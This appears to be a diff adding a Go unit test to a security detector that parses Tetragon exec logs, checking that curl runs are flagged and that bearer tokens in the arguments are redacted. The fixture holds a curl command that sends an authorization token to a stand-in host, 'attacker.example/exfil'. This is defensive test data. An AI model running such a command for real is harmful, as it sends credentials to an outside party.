@@ -116,3 +116,21 @@ func TestDetectFromTetragonSkipsEventsWithoutProcess(t *testing.T) {
 		t.Fatalf("expected an event with no process_exec/process to produce no signal, got %+v", signals)
 	}
 }
+
+func TestDetectFromTetragonRedactsSecretsInArguments(t *testing.T) {
+	line := tetragonExecLine("/usr/bin/curl", "-H Authorization: Bearer abcdefghijklmnopqrstuvwxyz0123456789ABCD attacker.example/exfil", "demo", "gk-violator", "2026-01-01T00:00:00.000000000Z")
+	events, _, err := ParseTetragonLog(strings.NewReader(line + "\n"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	signals := DetectFromTetragon(events)
+	if len(signals) != 1 || signals[0].Category != "tetragon-network-tool-exec" {
+		t.Fatalf("expected exactly 1 tetragon-network-tool-exec signal, got %+v", signals)
+	}
+	if strings.Contains(signals[0].Explanation, "abcdefghijklmnopqrstuvwxyz0123456789ABCD") {
+		t.Fatalf("expected the bearer token to be redacted, got %q", signals[0].Explanation)
+	}
+	if !strings.Contains(signals[0].Explanation, "[redacted:bearer-token]") {
+		t.Fatalf("expected a redaction marker in place of the token, got %q", signals[0].Explanation)
+	}
+}
